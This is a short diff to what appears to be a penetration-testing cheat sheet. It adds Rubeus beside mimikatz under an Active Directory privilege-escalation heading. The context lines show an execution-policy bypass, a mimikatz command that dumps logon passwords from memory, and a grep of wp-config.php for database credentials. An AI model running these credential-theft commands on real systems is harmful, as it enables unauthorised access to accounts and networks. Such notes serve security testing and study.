@@ -264,7 +264,7 @@ e.g. `cat wp-config.php | grep DB`
 
 
 ## PE for Active Directory
-mimikatz tool
+mimikatz tool and Rubeus.exe
 ```
 powershell -ep bypass
 .\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
